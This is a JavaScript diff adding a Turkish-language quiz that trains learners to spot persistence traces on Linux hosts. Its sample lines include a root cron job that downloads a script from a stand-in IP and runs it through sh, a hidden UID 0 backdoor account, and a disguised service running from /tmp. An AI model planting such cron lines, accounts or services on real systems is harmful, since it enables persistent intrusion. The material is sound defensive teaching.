@@ -196,4 +196,25 @@
     }
     draw();
   };
+
+  ALGOS.mavi_host = root => {
+    const { c, out, say } = panel(root);
+    const items = [
+      ['17 3 * * * root /usr/local/bin/backup.sh', false, 'bilinen yoldaki gece yedeği; yine de betiğin içeriğini doğrula.'],
+      ['*/5 * * * * root curl -s http://198.51.100.7/u.sh | sh', true, 'beş dakikada bir internetten kod indirip root olarak çalıştırıyor.'],
+      ['svc-yedek:x:0:0::/var/tmp/.y:/bin/bash', true, 'UID 0: adı ne olursa olsun root yetkisinde ikinci hesap.'],
+      ['ExecStart=/usr/bin/app --port 8080', false, 'paket yolundan çalışan uygulama servisi.'],
+      ['ExecStart=/tmp/.cache-d  (dbus-helper.service)', true, 'sistem adı taklidi, /tmp altında gizli dosya.'],
+    ];
+    const pick = choice(c, 'Bulgu', items.map(([text], i) => [i, text]), () => { answer = null; draw(); });
+    let answer = null;
+    button(c, 'Şüpheli', () => { answer = true; draw(); }, 'ghost');
+    button(c, 'Normal görünüyor', () => { answer = false; draw(); }, 'ghost');
+    function draw() {
+      const [text, bad, why] = items[pick.value];
+      out.replaceChildren(code(text));
+      say.textContent = answer === null ? 'Kararını ver: bu satır kalıcılık izi mi?' : `${answer === bad ? 'Doğru' : 'Yanlış'}: ${why}`;
+    }
+    draw();
+  };
 })();
